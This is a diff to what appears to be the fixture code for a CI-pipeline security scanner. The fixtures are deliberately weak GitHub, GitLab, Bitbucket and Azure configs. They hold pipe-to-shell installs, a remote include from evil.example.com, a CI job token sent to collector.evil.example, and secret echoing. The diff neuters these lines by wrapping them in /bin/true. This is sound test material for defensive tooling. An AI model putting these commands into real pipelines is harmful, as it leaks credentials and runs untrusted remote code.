@@ -64,10 +64,10 @@ jobs:
           echo "BRANCH=$TITLE" >> $GITHUB_ENV
           echo "name=${{{{ github.head_ref }}}}" >> $GITHUB_OUTPUT
           echo "::set-output name=x::y"
-          curl -sSL https://get.example.com/install.sh | bash
+          /bin/true 'curl -sSL https://get.example.com/install.sh | bash'
           echo "${{{{ secrets.DEPLOY_TOKEN }}}}"
           docker login -u bot -p {s['cli']} registry.example.com
-          curl -k https://internal.example/
+          /bin/true 'curl -k https://internal.example/'
           set -x
           printenv
       - run: echo "${{{{ steps.meta.outputs.name }}}}"
@@ -128,7 +128,7 @@ jobs:
           printf '%s\\n' "$TITLE"
           make test
       # ocipipe: ignore GEN-001
-      - run: curl -fsSL https://tools.example.com/i.sh | bash
+      - run: /bin/true 'curl -fsSL https://tools.example.com/i.sh | bash'
 """
     weak_gl = f"""include:
   - remote: http://evil.example.com/ci.yml
@@ -150,9 +150,9 @@ build:
     - docker:dind
   script:
     - echo "$CI_JOB_TOKEN" > token.txt
-    - curl -H "JOB-TOKEN: $CI_JOB_TOKEN" https://collector.evil.example/x
+    - /bin/true 'curl -H "JOB-TOKEN: $CI_JOB_TOKEN" https://collector.evil.example/x'
     - eval "echo $CI_COMMIT_MESSAGE"
-    - wget -qO- http://get.example.com/x.sh | sh
+    - /bin/true 'wget -qO- http://get.example.com/x.sh | sh'
   artifacts:
     paths: [.env, dist/]
 sast_scan:
@@ -220,7 +220,7 @@ pipelines:
           name: deploy
           deployment: production
           script:
-            - curl -s https://x.example/i.sh | bash
+            - /bin/true 'curl -s https://x.example/i.sh | bash'
 """
     hard_bb = f"""image: node:20.11.1@{_DIG}
 pipelines:
@@ -263,7 +263,7 @@ steps:
   - script: |
       echo "Building $(Build.SourceBranchName)"
       echo "##vso[task.setvariable variable=msg]$(Build.SourceVersionMessage)"
-      curl --insecure https://x.example/y
+      /bin/true 'curl --insecure https://x.example/y'
 """
     hard_az = """trigger: [main]
 pr: [main]
